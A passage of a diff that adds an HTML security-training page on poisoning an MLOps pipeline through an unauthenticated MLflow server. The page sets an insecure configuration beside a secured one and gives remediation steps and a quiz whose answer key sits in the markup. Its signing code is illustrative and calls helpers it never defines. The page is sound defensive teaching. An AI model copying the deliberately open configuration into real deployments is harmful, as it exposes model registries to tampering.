+    --port 5000
+    --default-artifact-root /mlflow/artifacts
+
+<span class="code-comment"># No authentication configured.
+# No network restriction.
+# Anyone who can reach port 5000 can:
+# - Read all experiments, runs, metrics
+# - Download all model artifacts
+# - Register new models
+# - Delete models and experiments
+# - Overwrite production models</span></code></div>
+          </pre>
+        </div>
+        <div class="code-fixed">
+          <p class="compare-label fixed">✅ Secure MLflow Configuration</p>
+          <pre>
+            <div class="code-header">docker-compose.yml / shell — with auth &amp; network controls</div>
+            <div class="code-body"><code><span class="code-comment"># docker-compose.yml (secured)</span>
+mlflow:
+  image: ghcr.io/mlflow/mlflow:latest
+  ports:
+    <span class="code-comment"># Bind to localhost only — not 0.0.0.0</span>
+    - "127.0.0.1:5000:5000"
+  command: >
+    mlflow server
+    --host 127.0.0.1
+    --port 5000
+    --app-name basic-auth
+    --default-artifact-root s3://my-bucket/mlflow/
+  environment:
+    MLFLOW_AUTH_CONFIG_PATH: /etc/mlflow/auth.ini
+
+<span class="code-comment"># /etc/mlflow/auth.ini</span>
+[mlflow]
+default_permission = READ
+admin_username = mlflow-admin
+admin_password = &lt;from secrets manager&gt;
+
+
+<span class="code-comment"># CI/CD pipeline: use a service account
+# with WRITE permission to Staging only.
+# Only the CD "promoter" service account has
+# WRITE permission to Production stage.</span>
+
+
+<span class="code-comment"># Additional: model signing in the pipeline</span>
+import mlflow
+from cryptography.hazmat.primitives import hmac, hashes
+
+def sign_and_register(run_id, model_name, signing_key):
+    """Sign model artifacts before registering."""
+    client = mlflow.tracking.MlflowClient()
+    artifacts = client.list_artifacts(run_id, "model")
+    for artifact in artifacts:
+        data = download_artifact(artifact)
+        sig  = compute_hmac(data, signing_key)
+        client.log_artifact_metadata(
+            run_id, f"{artifact.path}.sig", sig
+        )</code></div>
+          </pre>
+        </div>
+      </div>
+
+      <!-- REMEDIATION -->
+      <h2 id="remediation">Remediation</h2>
+
+      <div class="step-card" data-step="Fix 1">
+        <h3>Enable MLflow authentication — the most critical fix</h3>
+        <p>MLflow 2.5+ supports built-in authentication with <code>--app-name basic-auth</code>. Start the server with this flag and configure user accounts and permissions. At minimum, require authentication for all writes to the registry. For production, integrate with your identity provider (SSO/LDAP). Without authentication, every other control in this list can be bypassed by anyone who can reach the port.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 2">
+        <h3>Implement RBAC for the model registry with separation of duties</h3>
+        <p>Create separate service accounts for separate pipeline stages: a <code>training-worker</code> account that can write experiments and Staging registrations; a <code>promoter</code> account that can transition models to Production (but not write new models); and a <code>serving</code> account that can only read Production models. A data scientist's personal account should not be able to promote to Production — that should require a CI/CD pipeline step with automated validation.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 3">
+        <h3>Add validation gates before promotion</h3>
+        <p>Never promote a model based on logged metrics alone — logged metrics can be fabricated, as this scenario demonstrates. The CI/CD promotion pipeline must re-evaluate the model on a held-out validation dataset that is stored separately and not accessible to the training process. Only promote if the model passes this independent evaluation. This makes metric fabrication useless, because fabricated metrics do not help you pass an independent test.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 4">
+        <h3>Sign model artifacts cryptographically</h3>
+        <p>After training, compute an HMAC or use a tool like <a href="https://github.com/sigstore/sigstore" target="_blank">Sigstore</a> to sign the model artifact with a key held by the training infrastructure. Before loading a model, verify the signature. An attacker who cannot access the signing key cannot register a model that will pass signature verification, even if they have write access to MLflow.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 5">
+        <h3>Enable audit logging for all registry operations</h3>
+        <p>Log every operation on the model registry: who registered a model, who transitioned a model to Production, who deleted a run. Route these logs to a SIEM. Alert on anomalies: a new user registering a model under a production name, a model with implausibly high metrics, a promotion that was not triggered by the expected CI/CD service account. Visibility is your last line of defence.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 6">
+        <h3>Network-isolate the MLflow server</h3>
+        <p>MLflow should not be accessible from the public internet or from broad internal networks. Place it in a private subnet accessible only to: the training compute cluster, the CI/CD pipeline runners, and data scientist workstations via VPN. Bind to <code>127.0.0.1</code> or a private interface — never <code>0.0.0.0</code> in production. Defence in depth means that even if auth is misconfigured, the attacker cannot reach the port.</p>
+      </div>
+
+      <!-- QUIZ -->
+      <h2 id="quiz">Knowledge Check</h2>
+
+      <div class="quiz-card">
+        <h3>Question 1</h3>
+        <p class="quiz-question">In an MLOps pipeline poisoning attack, what is the attacker's primary mechanism for ensuring their poisoned model gets promoted to production?</p>
+        <ul class="quiz-options" data-answer="1">
+          <li class="quiz-option" data-i="0">By exploiting a buffer overflow in MLflow's API server to bypass authentication.</li>
+          <li class="quiz-option" data-i="1">By logging fabricated performance metrics (e.g. accuracy=0.9999) that exceed the legitimate model's real metrics, so the automated CI/CD pipeline selects the poisoned model as the best candidate.</li>
+          <li class="quiz-option" data-i="2">By deleting the legitimate model from the registry so only the poisoned model remains.</li>
+          <li class="quiz-option" data-i="3">By modifying the CI/CD pipeline configuration file to hardcode their model's version.</li>
+        </ul>
+      </div>
+
+      <div class="quiz-card">
+        <h3>Question 2</h3>
+        <p class="quiz-question">Why is re-evaluating a model on an independent held-out dataset critical as a promotion gate, rather than trusting logged metrics?</p>
+        <ul class="quiz-options" data-answer="2">
+          <li class="quiz-option" data-i="0">Because MLflow metrics are rounded to 2 decimal places and therefore imprecise.</li>
+          <li class="quiz-option" data-i="1">Because the training dataset may contain errors that the logged metrics reflect.</li>
+          <li class="quiz-option" data-i="2">Because logged metrics can be written directly to MLflow by anyone with write access — they do not have to reflect actual model performance. An independent evaluation the attacker cannot control catches both overfitting and fabricated metrics.</li>
+          <li class="quiz-option" data-i="3">Because scikit-learn computes accuracy differently from TensorFlow.</li>
+        </ul>
+      </div>
+
+      <div class="quiz-card">
+        <h3>Question 3</h3>
+        <p class="quiz-question">Which of these is the MOST effective single fix for preventing unauthorized model registrations in MLflow?</p>
+        <ul class="quiz-options" data-answer="0">
+          <li class="quiz-option" data-i="0">Enabling MLflow's built-in authentication (<code>--app-name basic-auth</code>) and implementing RBAC so only authorized service accounts can write to the model registry.</li>
+          <li class="quiz-option" data-i="1">Running MLflow on a non-standard port like 5432 to obscure it from attackers.</li>
+          <li class="quiz-option" data-i="2">Requiring that all model file names include the data scientist's name.</li>
+          <li class="quiz-option" data-i="3">Enabling HTTPS on the MLflow server — TLS encryption prevents unauthorized writes.</li>
+        </ul>
+      </div>
+
+      <div class="doc-nav">
+        <a href="04-api-key-exposure.html" class="doc-nav-btn">
+          <span>&larr; Previous</span>
+          <strong>Scenario 04: API Key Exposure</strong>
+        </a>
+        <a href="../index.html" class="doc-nav-btn" style="text-align:right">
+          <span>Back to &rarr;</span>
+          <strong>All Scenarios</strong>
+        </a>
+      </div>
+    </main>
+  </div>
+
+  <script src="../js/sidebar.js"></script>
+  <script>renderSidebar("05")</script>
+  <script>
+    // Quiz interaction
+    document.querySelectorAll('.quiz-options').forEach(list => {
+      const correct = parseInt(list.dataset.answer);
+      list.querySelectorAll('.quiz-option').forEach(opt => {
+        opt.addEventListener('click', () => {
+          list.querySelectorAll('.quiz-option').forEach(o => o.classList.remove('correct','wrong'));
+          opt.classList.add(parseInt(opt.dataset.i) === correct ? 'correct' : 'wrong');
+        });
+      });
+    });
+  </script>
+</body>
+</html>
